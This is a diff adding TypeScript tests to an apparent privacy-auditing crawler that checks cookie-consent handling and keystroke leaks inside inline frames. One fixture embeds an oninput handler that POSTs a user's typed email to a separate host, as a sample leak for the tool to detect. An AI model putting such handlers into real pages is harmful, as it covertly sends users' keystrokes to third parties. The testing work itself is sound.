@@ -396,6 +396,52 @@ test("second-layer rejection records both clicks' traffic but no comparison with
   assert.deepEqual(report.comparisons, []);
 });
 
+function inlineFrame(html: string, attributes = "") {
+  return `<iframe width="500" height="180" ${attributes} srcdoc="${html.replaceAll("&", "&amp;").replaceAll('"', "&quot;")}"></iframe>`;
+}
+
+test("an inline frame can expose a consent choice and send the typed value to another site", async () => {
+  const { arms, receipts, report } = await visit(
+    { activeInputProbe: true, comparisons: ["consent-reject"] },
+    (prefix, port) => `<input name="name">` + inlineFrame(`
+      <section role="dialog">We use cookies
+        <button onclick="fetch('${prefix}decline')">Reject all</button>
+      </section>
+      <input type="email" oninput="fetch('http://a.localhost:${port}${prefix}typed',
+        { method: 'POST', mode: 'no-cors', body: this.value })">`)
+  );
+  assert.deepEqual(receipts.map(paths), [["/", "control.js", "typed"], ["/", "control.js", "decline", "typed"]]);
+  for (const arm of arms) {
+    assert.equal(arm.consent.banner.hasFirstLayerReject, true);
+    assert.equal(arm.probes.consent.status, "complete");
+    assert.equal(arm.probes.keystrokes.status, "complete");
+    assert.equal(arm.keystrokes.fieldsTyped, 2);
+    assert.equal(arm.keystrokes.iframeFieldsTyped, 1);
+    assert.deepEqual(arm.keystrokes.leaks.map(leak => leak.domain), ["a.localhost"]);
+  }
+  assert.deepEqual(arms.map(arm => arm.consent.interaction.layer), [null, 1]);
+  assert.equal(arms[1].consent.interaction.frameUrl, undefined);
+  assert.doesNotMatch(JSON.stringify(report), /sblcanary/);
+});
+
+for (const hidden of [true, false]) {
+  test(`a ${hidden ? "hidden" : "sandboxed opaque"} inline frame receives no input or consent action`, async () => {
+    const { arms: [arm], receipts } = await visit(
+      { activeInputProbe: true, consentMode: "reject-all" },
+      prefix => '<input name="name">' + inlineFrame(`
+        <section role="dialog">We use cookies
+          <button onclick="fetch('${prefix}decline')">Reject all</button>
+        </section><input type="email" oninput="fetch('${prefix}typed')">`,
+        hidden ? 'style="opacity:0"' : 'sandbox="allow-scripts"')
+    );
+    assert.deepEqual(receipts.map(paths), [["/", "control.js"]]);
+    assert.equal(arm.keystrokes.fieldsTyped, 1);
+    assert.equal(arm.consent.interaction.clicked, false);
+    assert.equal(arm.probes.consent.status, hidden ? "complete" : "partial");
+    assert.equal(arm.probes.keystrokes.status, hidden ? "complete" : "partial");
+  });
+}
+
 test("a missing reject button produces no click and no reject delta", async () => {
   const { report, arms, receipts } = await visit({ comparisons: ["consent-accept", "consent-reject"] }, () => banner(false));
   assert.deepEqual(receipts.map(paths), [["/", "control.js"], ["/", "accepted", "analytics", "control.js"], ["/", "control.js"]]);
